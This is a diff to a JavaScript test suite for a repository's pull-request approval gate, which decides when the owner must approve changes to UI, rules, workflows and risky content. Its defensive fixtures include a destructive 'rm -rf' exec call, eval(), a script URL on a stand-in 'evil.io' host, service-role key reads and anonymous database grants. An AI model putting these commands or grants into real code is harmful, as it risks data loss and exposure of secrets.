@@ -1,7 +1,7 @@
 import assert from 'node:assert/strict'
-import { decisionApproval as rawDecisionApproval, requestText, approvedFramePaths, NEEDS_LEE_LABEL, GATE_CODE } from './decision-approval-gate.mjs'
+import { decisionApproval as rawDecisionApproval, requestText, approvedFramePaths, NEEDS_LEE_LABEL, GATE_CODE, requiredCheckerPaths, checkerBypass } from './decision-approval-gate.mjs'
 import { readFileSync } from 'node:fs'
-// 기존 시험은 승인 흐름만 본다 — 고위험 PR의 4대 보고(⑧)는 기본으로 갖춘 본문을 넣고, 보고 자체는 아래 ⑧ 시험이 따로 본다.
+// 기존 시험은 승인 흐름만 본다 — 고위험 4대 보고(⑧) 강제는 Lee 2026-11-21 폐지: 본문은 판정에 쓰이지 않는다(옛 본문을 넣어도 같은 결과).
 const GOOD_BODY = ['## 고위험 4대 보고', '- 무엇을 바꾸나: 시험용 변경 내용', '- 왜 필요한가: 시험용 이유 설명', '- 승인 시 남는 위험: 시험용 남는 위험', '- 미승인 시 영향: 시험용 영향 설명', '- 검증: https://github.com/KHOAILANG0926/jobi-app/actions/runs/1', ''].join('\n')
 const decisionApproval = (o) => rawDecisionApproval({ body: GOOD_BODY, ...o })
 const sha = 'a'.repeat(40), old = 'b'.repeat(40)
@@ -39,6 +39,21 @@ assert.equal(gate({ files: frame, comments: [lee(`LEE-DEMO-APPLY ${sha}\n\n_Gene
 const leeReview = [{ user: { login: 'KHOAILANG0926' }, state: 'APPROVED', commit_id: sha }]
 assert.equal(gate({ files: frame, reviews: leeReview }).approved, true, '화면 틀은 Lee GitHub 승인 리뷰로 통과')
 assert.equal(gate({ files: frame, comments: [lee(`LEE-DEMO-APPLY ${old}`)] }).approved, false, '옛 커밋 승인은 무효')
+// 앱 화면 디자인(대표 2026-11-29): src/app/**의 .tsx·.css 변경은 대표가 현재 커밋에 Approve해야 병합 — 기존 판정 경로 재사용. 시험 파일·데이터/훅(.ts)은 대상 아님.
+{
+  const appUi = [{ filename: 'src/app/screens/HomeScreen.tsx', patch: '+x' }]
+  const appCss = [{ filename: 'src/app/app.css', patch: '+x' }]
+  assert.equal(gate({ files: appUi }).approved, false, '앱 화면(.tsx) 변경은 대표 Approve 전 막힘')
+  assert.equal(gate({ files: appCss }).approved, false, '앱 스타일(.css) 변경은 대표 Approve 전 막힘')
+  assert.deepEqual(gate({ files: appUi }).reasons, ['앱 화면 디자인(대표가 Preview에서 직접 확인 후 Approve)'])
+  assert.equal(gate({ files: appUi, comments: [{ user: { login: 'claude[bot]' }, body: '<!-- claude-codex-reply --> 시안과 같습니다. 병합해도 됩니다.' }] }).approved, false, 'Claude·GPT 의견·자동 검사 통과로는 우회 불가')
+  assert.equal(gate({ files: appUi, reviews: leeReview }).approved, true, '대표의 현재 커밋 Approve 리뷰로 통과')
+  assert.equal(gate({ files: appUi, reviews: [{ user: { login: 'KHOAILANG0926' }, state: 'APPROVED', commit_id: old }] }).approved, false, '옛 커밋 승인은 무효')
+  assert.equal(gate({ files: [{ filename: 'src/app/data/popularSearch.ts', patch: '+x' }] }).approved, true, '앱 데이터·훅(.ts)은 화면 모양이 아니라 자동 진행')
+  assert.equal(gate({ files: [{ filename: 'src/app/biz/applicantNotes.test.ts', patch: '+x' }] }).approved, true, '앱 시험 파일은 자동 진행')
+  assert.equal(gate({ files: [{ filename: 'src/components/Foo.tsx', patch: '+x' }] }).approved, true, '웹 화면은 이 규칙의 대상이 아님(기존 규칙 그대로)')
+  assert.equal(gate({ files: [{ filename: 'src/other/x.tsx', previous_filename: 'src/app/screens/HomeScreen.tsx', patch: '+x' }] }).approved, false, '앱 화면 파일을 다른 곳으로 옮겨 우회 불가(옛 경로도 판정)')
+}
 assert.equal(gate({ files: frame, comments: [lee(`LEE-APPROVE ${sha}`)] }).approved, false, 'S3-2: LEE-APPROVE 댓글도 인정 안 함')
 assert.equal(gate({ files: doc, comments: [lee(`LEE-DEMO-APPLY ${sha}`)] }).approved, false, '결정 문서는 데모 적용 표시를 인정하지 않음')
 assert.equal(gate({ files: [{ filename: 'src/lib/jobCoords.ts', patch: '+x' }, { filename: 'scripts/ops/x.mjs', patch: '+x' }] }).approved, true, '틀이 아닌 파일만 바꾼 정상 PR은 영향 없음')
@@ -53,7 +68,8 @@ for (const f of ['.github/workflows/pr-checks.yml', '.github/approved-migrations
   assert.deepEqual(gate({ files: [{ filename: f }] }).reasons, ['검사·보호 장치'])
   assert.equal(gate({ files: [{ filename: f }], reviews: leeReview }).approved, true, `${f} with Lee review passes`)
 }
-for (const f of ['scripts/ops/x.mjs', 'supabase/migrations/20261114_x.sql', 'CLAUDE.md', 'src/lib/a.ts', 'scripts/checkpoint.mjs']) assert.ok(!GATE_CODE(f), `${f} is not gate code`)
+for (const f of ['scripts/ops/x.mjs', 'supabase/migrations/20261114_x.sql', 'src/lib/a.ts', 'scripts/checkpoint.mjs']) assert.ok(!GATE_CODE(f), `${f} is not gate code`)
+for (const f of ['AGENTS.md', 'CLAUDE.md', '.claude/RULES_CORE.md']) assert.ok(GATE_CODE(f), `${f} is gate code (규칙 문서 전체 수동 Approve, Lee 2026-11-23)`)
 assert.equal(gate({ labels: ['ai-team'] }).required, false, '다른 라벨은 영향 없음')
 assert.equal(gate({ labels: [NEEDS_LEE_LABEL], files: frame }).reasons.length, 2, '둘 다 해당하면 이유 두 가지')
 assert.match(requestText(sha, ['src/pages/JobDetail.tsx'], ['승인된 화면 틀']), /승인된 화면 틀/)
@@ -125,22 +141,21 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
   assert.equal(leeApprovedAt(okReviews, '', 'viecganban-bot'), false, 'head를 모르면 무효(닫힌 실패)')
 
   const wf = '.github/workflows/status-report.yml'
-  assert.equal(evaluateFiles([wf], '').length, 1, 'status 워크플로: 승인 없으면 실패(라벨만으로는 안 됨 — 이 검사는 라벨을 보지 않음)')
-  assert.equal(evaluateFiles([wf], '', {}, { statusWorkflowApproved: false }).length, 1, '무효 승인이면 실패')
-  assert.equal(evaluateFiles([wf], '', {}, { statusWorkflowApproved: true }).length, 0, '유효한 Lee 승인이면 통과')
-  assert.equal(evaluateFiles([wf], '', {}, { statusWorkflowApproved: 'yes' }).length, 1, '참 값(true)만 인정')
+  // S1 후속(Lee 2026-11-20 승인 판정 한 곳): status 워크플로의 대표 승인 판정은 approval-gate(decisionApproval) 한 곳 — 정책 검사는 '승인 대기'만으로 실패시키지 않는다(책임 이동).
+  assert.equal(evaluateFiles([wf], '').length, 0, 'status 워크플로: 정책 검사는 승인 대기만으로 실패하지 않음(승인 판정은 approval-gate)')
+  assert.equal(decisionApproval({ files: [{ filename: wf, status: 'modified', patch: '+x' }], reviews: [], comments: [], author: 'viecganban-bot', sha: head }).approved, false, 'status 워크플로: approval-gate가 승인 없이는 차단(라벨만으로는 안 됨)')
   for (const other of ['STATUS.md', 'scripts/status/generate-status.mjs'])
-    assert.equal(evaluateFiles([wf, other], '', {}, { statusWorkflowApproved: true }).filter((e) => e.startsWith(other)).length, 1, `승인이 있어도 ${other}는 예전처럼 실패`)
+    assert.equal(evaluateFiles([wf, other], '').filter((e) => e.startsWith(other)).length, 1, `${other}는 승인과 상관없이 정책 검사가 실패`)
 
   // 독립 검토 지적(2회, 방법 변경): 바뀐 파일은 git의 NUL 구분 목록에서 — 이름 바꾸기 예전 이름·특수 글자·' b/' 경로도 정확히
   { const { parseNameStatusZ } = await import('./check-repository-policy.mjs')
     for (const from of ['scripts/status/status-lib.mjs', 'STATUS.md']) {
       const files = parseNameStatusZ(`R100\0${from}\0.github/workflows/status-x.yml\0`)
       assert.deepEqual(files, [from, '.github/workflows/status-x.yml'], `이름 바꾸기 예전·새 이름: ${from}`)
-      assert.ok(evaluateFiles(files, '', {}, { statusWorkflowApproved: true }).some((e) => e.startsWith(from)), `승인이 있어도 ${from} 옮기기는 실패`) }
+      assert.ok(evaluateFiles(files, '').some((e) => e.startsWith(from)), `${from} 옮기기는 승인과 상관없이 실패`) }
     const odd = parseNameStatusZ('M\0scripts/status/a b/c.mjs\0M\0.github/workflows/status-"q".yml\0D\0STATUS.md\0')
     assert.deepEqual(odd, ['scripts/status/a b/c.mjs', '.github/workflows/status-"q".yml', 'STATUS.md'], "' b/'·따옴표 경로도 그대로")
-    assert.equal(evaluateFiles(odd, '', {}, { statusWorkflowApproved: true }).length, 2, "scripts/status·STATUS.md는 승인이 있어도 실패")
+    assert.equal(evaluateFiles(odd, '').length, 2, "scripts/status·STATUS.md는 승인과 상관없이 실패(status 워크플로는 정책 검사 대상 아님)")
     assert.throws(() => parseNameStatusZ('M\0'), /끊김/, '끊긴 목록은 실패')
     assert.throws(() => parseNameStatusZ('??\0x\0'), /읽지 못함/, '모르는 상태는 실패') }
   // 병합 판정(decisionApproval)도 같은 함수: 승인 뒤 변경 요청·옛 커밋은 병합 불가
@@ -162,12 +177,12 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
   const lee = [{ user: { login: 'KHOAILANG0926' }, state: 'APPROVED', commit_id: h, submitted_at: '2026-11-15T10:00:00Z' }]
   const run = (paths, reviews = []) => da({ files: paths.map((filename) => ({ filename, status: 'modified', patch: '+x' })), reviews, comments: [], sha: h, author: 'viecganban-bot' })
   // 정상: Lee 승인 없이 통과(일일이 승인으로 되돌아가지 않음)
-  for (const p of ['src/lib/salaryReader.ts', 'api/_lib/auto-location-runtime.mjs', 'crawler/ingest_gateway.py', 'scripts/ops/app-smoke.mjs', 'policy/job-posting-rules.json',
-    'supabase/migrations/20261115000000_x.sql', 'supabase/tests/x.local.sql', 'docs/ops/note.md', 'public/images/a.png', 'CLAUDE.md', 'WORK_LOG.md', '.claude/RULES_CORE.md', 'test-fixtures/ocr/a.png']) {
+  for (const p of ['src/lib/salaryReader.ts', 'api/_lib/auto-location-runtime.mjs', 'crawler/ingest_gateway.py', 'scripts/ops/app-smoke.mjs',
+    'supabase/migrations/20261115000000_x.sql', 'supabase/tests/x.local.sql', 'docs/ops/note.md', 'public/images/a.png', 'WORK_LOG.md', 'test-fixtures/ocr/a.png']) {
     const r = run([p]); assert.equal(r.approved, true, `정상 통과: ${p}`); assert.equal(r.risk, 'normal', p)
   }
   // 고위험: Lee 승인 전 막힘, 승인 뒤 통과
-  for (const p of ['.github/workflows/x.yml', 'scripts/ci/claude-publish.mjs', 'docs/decisions/ko/0009-x.md', 'AGENTS.md', 'scripts/check-repository-policy.mjs']) {
+  for (const p of ['scripts/ci/claude-publish.mjs', 'docs/decisions/ko/0009-x.md', 'AGENTS.md', 'CLAUDE.md', '.claude/RULES_CORE.md', 'scripts/check-repository-policy.mjs', 'policy/job-posting-rules.json']) {
     const r = run([p]); assert.equal(r.approved, false, `고위험 막힘: ${p}`); assert.equal(r.risk, 'high', p)
     assert.equal(run([p], lee).approved, true, `고위험 Lee 승인 뒤 통과: ${p}`)
   }
@@ -189,9 +204,9 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
   console.log('S4 ⑥ 위험도 판단 불가 시험 통과(정상 13·고위험 5·판단 불가 10·섞임·승인 종류)')
 }
 
-// S4 ⑦⑧ 바뀐 줄 내용 위험 + 고위험 4대 보고(Lee 2026-11-15): 경로가 일반이어도 내용으로 올리고, 분석 실패는 고위험, 보고 없으면 승인해도 막힘
+// S4 ⑦ 바뀐 줄 내용 위험(Lee 2026-11-15): 경로가 일반이어도 내용으로 올리고, 분석 실패는 고위험. ⑧ 4대 보고 강제는 Lee 2026-11-21 폐지(승인만으로 통과)
 {
-  const { contentRisks, highRiskReport, reportRequestText, REPORT_REQUEST_MARKER } = await import('./decision-approval-gate.mjs')
+  const { contentRisks } = await import('./decision-approval-gate.mjs')
   const h = 'e'.repeat(40), repo = 'KHOAILANG0926/jobi-app'
   const leeOk = [{ user: { login: 'KHOAILANG0926' }, state: 'APPROVED', commit_id: h, submitted_at: '2026-11-15T10:00:00Z' }]
   const mk = (filename, patch, extra = {}) => ({ filename, status: 'modified', patch, ...extra })
@@ -202,7 +217,7 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
     mk('src/a.ts', '@@\n+fetch("https://maps.vietmap.vn/api")'), mk('src/b.ts', undefined, { status: 'renamed', changes: 0 }), { filename: 'public/a.png', status: 'added' }]) {
     const r = run([f]); assert.equal(r.approved, true, `정상 통과: ${f.filename}`); assert.equal(r.risk, 'normal')
   }
-  // 고위험(내용): 보고·승인 모두 있어야 통과
+  // 고위험(내용): Lee 승인(최신 커밋)이 있어야 통과
   const high = [
     ['supabase/migrations/20261201000000_x.sql', '@@\n+create policy p on t for select using (true);', 'DB 권한'],
     ['supabase/migrations/20261201000001_x.sql', '@@\n+grant select on t to anon;', 'DB 권한'],
@@ -218,17 +233,68 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
     const f = mk(filename, patch)
     assert.equal(run([f]).approved, false, `내용 고위험 승인 전 막힘: ${tag} ${filename}`)
     assert.equal(run([f]).risk, 'high', filename)
-    assert.equal(run([f], { reviews: leeOk }).approved, true, `승인+보고 뒤 통과: ${filename}`)
-    assert.equal(run([f], { reviews: leeOk, body: '' }).approved, false, `보고 없으면 승인해도 막힘: ${filename}`)
+    assert.equal(run([f], { reviews: leeOk }).approved, true, `승인 뒤 통과: ${filename}`)
+    assert.equal(run([f], { reviews: leeOk, body: '' }).approved, true, `4대 보고 없어도 Lee 승인이면 통과(11-21 폐지): ${filename}`)
+    assert.equal(run([f], { body: '' }).approved, false, `승인 없으면 계속 막힘: ${filename}`)
   }
   // 삭제된 줄도 본다(권한 검사를 지우는 변경)
   assert.ok(contentRisks([mk('supabase/migrations/20261201000003_x.sql', '@@\n-drop policy "p" on t;')]).length, '삭제된 policy 줄도 위험')
+  // 덧대기 관리(결정 0008): 코드에 예외(공고 번호·id 비교)를 넣으면 대표 승인, 지우거나 일반 기능을 고치면 자동 병합 그대로(7번 — 정상 개선·공통 엔진 수정은 승인 대상 아님)
+  assert.ok(run([mk('crawler/x.py', '@@\n+    if job_id == 5438:')]).reasons.some((r) => r.includes('관리 영역 밖 예외 코드')), '코드 예외 추가 → 대표 승인')
+  assert.ok(run([mk('src/lib/x.ts', "@@\n+const SPECIAL = ['sb-5438']")]).required, 'sb-번호 상수 추가 → 대표 승인')
+  assert.equal(run([mk('src/lib/x.ts', '@@\n-if (job.id === 5438) return 1')]).required, false, '예외 제거는 자동 병합')
+  assert.equal(run([mk('src/lib/addressReader.ts', '@@\n-const a = readA(x)\n+const a = readA(x.trim())')]).required, false, '공통 엔진 수정은 자동 병합')
+  assert.equal(run([mk('src/lib/x.test.ts', '@@\n+assert(job.id === 5438)')]).required, false, '시험 파일의 번호는 대상 아님')
+  // 2026-12-03 보완(Lee 승인, #1380 34건): 파이썬 get("id")·migration SQL 공고 번호 예외 → 대표 승인, 회사·직종·지역 값 비교 → 검토 필요(대표 확인), 정규식 .exec는 명령 실행이 아님
+  assert.ok(run([mk('crawler/job_quality.py', '@@\n+    if rec.get("id") == 4824:')]).reasons.some((r) => r.includes('관리 영역 밖 예외 코드')), '파이썬 get("id") 예외 → 대표 승인(#1380 6-05)')
+  assert.ok(contentRisks([mk('supabase/migrations/20261203999999_x.sql', '@@\n+update public.local_jobs set admin_hidden = true where id = 4824;')]).some((r) => r.includes('관리 영역 밖 예외 코드')), 'migration 공고 번호 예외 → 대표 승인(#1380 6-06)')
+  assert.ok(contentRisks([mk('src/lib/cardPhoto.ts', "@@\n+export const probe = (company: string) => (company === 'CÔNG TY TNHH KDA' ? 1 : 0)")]).some((r) => r.includes('검토 필요')), '회사 이름 비교 → 검토 필요(#1380 4a)')
+  assert.equal(run([mk('src/lib/x.ts', "@@\n+const company = typeof body?.company === 'string' ? body.company : ''")]).required, false, 'typeof 검사는 자동 병합')
+  // Codex P1 보완(Lee 2026-12-04): 공통 엔진 우회 의심은 checks 경고만이 아니라 병합 판정(approval-gate)도 대표 확인으로 넘긴다 — 같은 판정(policy-registry 한 곳)
+  {
+    const owners = new Map([['salary', new Set(['src/lib/salaryReader.ts'])]])
+    const probe = mk('src/lib/probe.ts', '@@\n+export function parseSalaryAmount(s: string) { return Number(s) }')
+    assert.ok(contentRisks([probe], { engineOwners: owners }).some((r) => r.includes('공통 엔진 우회')), '판독 영역 소유 파일 밖 새 판독 함수 → 검토 필요(#1380 5d)')
+    const r = run([probe], { engineOwners: owners })
+    assert.ok(r.required && !r.approved && r.reasons.some((x) => x.includes('공통 엔진 우회')), '엔진 우회 의심 PR은 대표 Approve 전 병합 안 됨')
+    assert.ok(run([probe], { engineOwners: owners, reviews: leeOk }).approved, '대표 Approve(이 커밋) 뒤 통과')
+    assert.equal(run([mk('src/lib/salaryReader.ts', '@@\n+export function parseSalaryRange(s: string) { return [s] }')], { engineOwners: owners }).required, false, '소유 파일 안 판독 함수 추가(공통 엔진 수정)는 자동 병합')
+    assert.equal(run([mk('src/lib/addr.ts', '@@\n+export function readAddressLine(s: string) { return s }')], { engineOwners: owners }).required, false, '그 영역의 첫 판독 함수는 자동 병합')
+    assert.ok(contentRisks([probe]).some((r) => r.includes('소유 파일 확인 불가')), '소유 파일을 못 읽으면 새 판독 함수는 검토 필요(닫힌 방향)')
+    assert.equal(run([probe, mk('src/lib/salaryReader.ts', '@@\n-export function parseSalaryAmount(s: string) { return Number(s) }')], { engineOwners: owners }).required, false, '같은 PR에서 원래 정의를 지운 옮기기는 자동 병합(ef0b51bd 재생 오탐)')
+    // Codex P1(#1406): 기존 판독 함수 정의 줄만 고친 것(같은 파일에서 지우고 다시 씀)은 옮기기가 아니고, 이름 앞부분이 같아도(parseSalaryRange·parseSalaryAmount) 다른 함수다
+    const edit = mk('src/lib/salaryReader.ts', '@@\n-export function parseSalaryRange(s: string) {\n+export function parseSalaryRange(s: string, unit = "month") {')
+    const r2 = run([edit, probe], { engineOwners: owners })
+    assert.ok(r2.required && !r2.approved && r2.reasons.some((x) => x.includes('공통 엔진 우회')), 'Codex 재현: 기존 함수 인자 수정 + 다른 파일 새 판독 함수 → 대표 Approve 필요')
+    assert.ok(run([mk('src/lib/salaryReader.ts', '@@\n-export function parseSalaryRange(s: string) { return [s] }'), probe], { engineOwners: owners }).required, '앞부분만 같은 다른 이름 함수를 지운 것은 옮기기 아님(전체 이름 일치)')
+    assert.equal(run([edit], { engineOwners: owners }).required, false, '기존 판독 함수 수정만은 자동 병합')
+    assert.ok(run([mk('src/lib/salaryReader.test.ts', '@@\n-function parseSalaryAmount(s) { return Number(s) }'), probe], { engineOwners: owners }).required, 'Codex 재현 2: 시험 파일 도우미 삭제 + 같은 이름 새 운영 판독 함수 → 대표 Approve 필요')
+    // Codex P1(#1406 세 번째): 옮기기는 출발지 1곳 ↔ 목적지 1곳 — 원래 정의 1곳을 지우고 같은 이름을 두 파일에 만들면 남는 하나는 엔진 우회(대표 Approve)
+    const del = mk('src/lib/salaryReader.ts', '@@\n-export function parseSalaryAmount(s: string) { return Number(s) }')
+    const a = mk('src/lib/salaryA.ts', '@@\n+export function parseSalaryAmount(s: string) { return Number(s) }'), b = mk('src/lib/salaryB.ts', '@@\n+export function parseSalaryAmount(s: string) { return parseInt(s) }')
+    const r3 = run([del, a, b], { engineOwners: owners })
+    assert.ok(r3.required && !r3.approved && r3.touched.length === 1 && r3.touched[0].startsWith('src/lib/salaryB.ts') && r3.touched[0].includes('공통 엔진 우회'), 'Codex 재현 3: 출발지 1곳 + 목적지 2곳 → 남는 목적지는 대표 Approve 필요')
+    assert.equal(run([del, a], { engineOwners: owners }).required, false, '출발지 1곳 → 목적지 1곳 옮기기는 자동 병합')
+    assert.equal(run([del, mk('src/lib/salaryC.ts', '@@\n-export function parseSalaryAmount(s: string) { return 0 }'), a, b], { engineOwners: owners }).required, false, '출발지 2곳 → 목적지 2곳은 각각 옮기기')
+    assert.ok(run([del, mk('src/lib/salaryA.ts', '@@\n+export function parseSalaryAmount(s: string) { return Number(s) }\n+export function parseSalaryAmount2(s: string) { return 1 }')], { engineOwners: owners }).required, '한 목적지 파일에 함께 만든 다른 판독 함수는 기존 승인 게이트로')
+    assert.equal(run([mk('src/lib/probe.test.ts', '@@\n+export function parseSalaryAmount(s: string) { return Number(s) }')], { engineOwners: owners }).required, false, '시험 파일은 대상 아님')
+    const { engineOwnersFromDisk } = await import('./ci/policy-registry.mjs')
+    const disk = engineOwnersFromDisk()
+    assert.ok(disk?.get('salary')?.size && disk.get('address')?.size && disk.get('company')?.size, '실제 저장소에서 급여·주소·회사 판독 소유 파일을 읽음')
+  }
+  assert.equal(run([mk('src/lib/probe.ts', '@@\n+const m = /(\\d+)\\s*tr/i.exec(s)')]).required, false, '정규식 .exec는 명령 실행 아님(#1380 5d-x 오탐)')
+  assert.ok(run([mk('scripts/x.mjs', "@@\n+cp.execSync('ls')")]).required, '자식 프로세스 execSync는 그대로 위험')
+  assert.ok(run([mk('scripts/x.mjs', "@@\n+cp.exec('rm -rf x')")]).required, '문자열 명령 .exec는 그대로 위험')
+  assert.ok(run([mk('scripts/x.mjs', "@@\n+execFileSync('git', ['log'])")]).required, 'execFileSync는 그대로 위험')
+  assert.equal(run([mk('scripts/ops/x.mjs', "@@\n+const links = await page.$$eval('a[href]', (as) => as.length)")]).required, false, 'Playwright $$eval·$eval은 eval이 아님(재생 오탐)')
+  assert.ok(run([mk('scripts/x.mjs', "@@\n+const v = eval(code)")]).required, 'eval()은 그대로 위험')
   // 같은 주소를 그대로 두고 옮기는 변경은 새 주소가 아님
   assert.deepEqual(contentRisks([mk('src/c.ts', '@@\n-fetch("https://api.old-vendor.io/v1")\n+fetch("https://api.old-vendor.io/v2")')]), [], '이전에도 쓰던 주소')
-  // 분석 실패는 고위험(닫힌 실패): 코드 파일 patch 없음·변경 파일 목록 비어 있음
-  { const r = run([{ filename: 'src/big.ts', status: 'modified' }]); assert.equal(r.approved, false, 'patch 없음 → 판단 불가 보류'); assert.equal(r.risk, 'unknown'); assert.ok(r.reasons.includes('위험도 판단 불가')) }
-  { const r = run([]); assert.equal(r.approved, false, '변경 파일 목록이 비면 보류'); assert.ok(r.reasons.includes('위험도 판단 불가')) }
-  assert.equal(run([{ filename: 'src/big.ts', status: 'modified' }], { reviews: leeOk }).approved, true, '판단 불가도 보고+승인 뒤 통과')
+  // 정보 조회 실패(Lee 2026-11-23): 코드 파일 patch 없음·변경 파일 목록 비어 있음은 위험 판정이 아니라 조회 오류 → 병합 보류 + 자동 재확인(대표 승인 요청 아님, retry)
+  { const r = run([{ filename: 'src/big.ts', status: 'modified' }]); assert.equal(r.approved, false, 'patch 없음 → 보류'); assert.equal(r.retry, true, '자동 재확인'); assert.ok(r.reasons.includes('정보 조회 실패(자동 재확인)')); assert.ok(!r.reasons.includes('위험도 판단 불가')) }
+  { const r = run([]); assert.equal(r.approved, false, '변경 파일 목록이 비면 보류'); assert.equal(r.retry, true) }
+  { const r = run([{ filename: 'src/big.ts', status: 'modified' }, { filename: 'AGENTS.md', status: 'modified', patch: '+x' }]); assert.equal(r.retry, undefined, '다른 승인 사유가 있으면 그대로 대표 승인'); assert.ok(r.reasons.includes('검사·보호 장치')) }
+  assert.equal(run([{ filename: 'src/big.ts', status: 'modified' }], { reviews: leeOk }).approved, true, '조회 실패도 대표가 승인하면 통과')
   // 검토 지적 1: 운영 DB에서 실행되는 supabase/tests/*_production_check.sql은 내용 검사 대상, 로컬 전용만 제외
   assert.equal(run([mk('supabase/tests/x_production_check.sql', '@@\n+grant all on t to anon;')]).approved, false, 'production_check.sql 권한 변경은 승인 대상')
   assert.equal(run([mk('supabase/tests/x.local.sql', '@@\n+grant all on t to anon;')]).approved, true, '로컬 전용 시험 SQL은 제외')
@@ -240,9 +306,10 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
   assert.equal(run([mk('src/e.ts', '@@\n+const u = "//evil.io/x.js"')]).approved, false, '//host 형태')
   assert.equal(run([mk('src/e.ts', '@@\n+// 설명 주석입니다 https://www.google.com/maps 참고')]).approved, true, '허용 주소 주석은 통과')
   assert.equal(run([mk('src/e.ts', '@@\n+const a = x // note\n+const b = "https://www.google.com:443/q"')]).approved, true, '주석 //·포트는 오탐 아님')
-  // 검토관 지적(2차): 운영에서 실행되는 api/·crawler/는 시험 이름·폴더여도 내용 검사
-  for (const f of ['api/test/x.mjs', 'api/x.test.mjs', 'api/fixtures/y.mjs', 'crawler/test_a.py', 'crawler/tests/b.py']) assert.equal(run([mk(f, '@@\n+const k = process.env.SUPABASE_SERVICE_ROLE_KEY')]).approved, false, `배포 폴더는 시험 이름이어도 검사: ${f}`)
-  assert.equal(run([mk('src/a.test.ts', '@@\n+const k = process.env.SUPABASE_SERVICE_ROLE_KEY')]).approved, true, '배포 밖 시험 파일은 제외')
+  // 검토관 지적(2차) + Lee 2026-11-23: Vercel이 함수로 배포하는 api/ 파일(밑줄 시작 제외)은 시험 이름이어도 내용 검사 — 밑줄 파일·crawler/ 시험은 단순 문자열(exec·KEY·fetch)이 사유가 아님
+  for (const f of ['api/test/x.mjs', 'api/x.test.mjs', 'api/fixtures/y.mjs']) assert.equal(run([mk(f, '@@\n+const k = process.env.SUPABASE_SERVICE_ROLE_KEY')]).approved, false, `배포되는 api 파일은 시험 이름이어도 검사: ${f}`)
+  for (const f of ['api/_x.test.ts', 'api/_lib/a.test.ts', 'crawler/test_a.py', 'crawler/tests/b.py', 'src/a.test.ts']) assert.equal(run([mk(f, '@@\n+const k = process.env.SUPABASE_SERVICE_ROLE_KEY; exec("x"); fetch("https://new-host.example.io/a")')]).approved, true, `시험 파일의 단순 문자열은 승인 사유 아님: ${f}`)
+  assert.equal(run([mk('supabase/tests/x_production_check.sql', '@@\n+grant all on t to anon;')]).approved, false, 'production_check는 시험 파일이 아니다')
   // 검토관 지적(이름 변경 우회): 고위험 경로의 파일을 일반 경로로 옮겨도 옛 경로(previous_filename)로 고위험 판정
   const mv = (from, to) => ({ filename: to, previous_filename: from, status: 'renamed', changes: 0 })
   for (const [from, to, why] of [['.github/workflows/pr-checks.yml', 'docs/ops/pr-checks.txt', '워크플로'], ['scripts/check-repository-policy.mjs', 'scripts/ops/x.mjs', '검사 스크립트'],
@@ -250,7 +317,7 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
     ['scripts/ci/claude-publish.mjs', 'crawler/p.py', 'scripts/ci'], ['AGENTS.md', 'docs/AGENTS.md', 'AGENTS.md']]) {
     const r = run([mv(from, to)])
     assert.equal(r.approved, false, `이름 변경 우회 차단(${why}): ${from} → ${to}`); assert.equal(r.risk, 'high', why)
-    assert.equal(run([mv(from, to)], { reviews: leeOk }).approved, true, `보고+승인 뒤 통과: ${why}`)
+    assert.equal(run([mv(from, to)], { reviews: leeOk }).approved, true, `승인 뒤 통과: ${why}`)
   }
   { const r = rawDecisionApproval({ files: [mv('src/pages/JobDetail.tsx', 'src/pages/JobDetailOld.tsx')], reviews: [], comments: [], sha: h, author: 'viecganban-bot', body: GOOD_BODY, repo, framePaths: ['src/pages/JobDetail.tsx'] })
     assert.equal(r.approved, false, '승인된 화면 틀 파일 이름 변경 차단'); assert.ok(r.reasons.includes('승인된 화면 틀')) }
@@ -260,24 +327,11 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
   assert.equal(run([mv('docs/x.md', '.github/workflows/x.yml')]).approved, false, '일반 → 워크플로 경로')
   // 이름 변경과 함께 내용도 바뀌면 새 파일 내용도 검사
   assert.equal(run([{ filename: 'src/b.ts', previous_filename: 'src/a.ts', status: 'renamed', changes: 2, patch: '@@\n+const k = process.env.SUPABASE_SERVICE_ROLE_KEY' }]).approved, false, '이름 변경 + 위험 내용')
-  // 4대 보고 형식
-  const body = (o = {}) => ['## 고위험 4대 보고', `- 무엇을 바꾸나: ${o.what ?? '로그인 검사 줄을 추가'}`, `- 왜 필요한가: ${o.why ?? '관리자 기능 보호'}`, `- 승인 시 남는 위험: ${o.risk ?? '검사 우회 시 노출'}`, `- 미승인 시 영향: ${o.impact ?? '관리자 기능 보호 지연'}`, `- 검증: ${o.link ?? `https://github.com/${repo}/actions/runs/123`}`].join('\n')
-  assert.equal(highRiskReport(body(), repo).ok, true, '갖춘 보고')
-  assert.deepEqual(highRiskReport('', repo).missing.length, 5, '본문 없음 → 5개 모두 없음')
-  assert.deepEqual(highRiskReport(body({ why: '' }), repo).missing, ['왜 필요한가'])
-  assert.deepEqual(highRiskReport(body({ risk: 'TODO' }), repo).missing, ['승인 시 남는 위험'])
-  assert.deepEqual(highRiskReport(body({ impact: '-' }), repo).missing, ['미승인 시 영향'])
-  assert.deepEqual(highRiskReport(body({ link: 'https://example.com/x' }), repo).missing, ['검증 링크(실행 기록·커밋·PR 주소)'], '다른 저장소·외부 링크는 검증 링크가 아님')
-  assert.deepEqual(highRiskReport(body({ link: 'https://github.com/other/repo/actions/runs/1' }), repo).missing.length, 1, '다른 저장소 링크 무효')
-  assert.equal(highRiskReport('<!--\n' + body() + '\n-->', repo).ok, false, '주석 안에 숨긴 보고는 인정 안 함')
-  assert.equal(highRiskReport(body() + '\n## 다른 칸\n- 무엇을 바꾸나: 위조', repo).ok, true)
-  assert.equal(highRiskReport('## 다른 칸\n' + body().replace('## 고위험 4대 보고', '### 고위험 4대 보고'), repo).ok, false, '정해진 제목(##)이 있어야 함')
-  // 보고가 없으면 승인 요청 대신 보고 요청 문구
-  const r = run([mk('src/c.ts', '@@\n+fetch("https://api.new-vendor.io/v1")')], { body: '' })
-  assert.equal(r.report.ok, false)
-  assert.ok(reportRequestText(h, r.reasons, r.report.missing).startsWith(REPORT_REQUEST_MARKER))
+  // 4대 보고 폐지(11-21): 본문이 비어도 승인 요청 문구(보고 요청 아님) 대상이며, 승인 없으면 막힘·있으면 통과
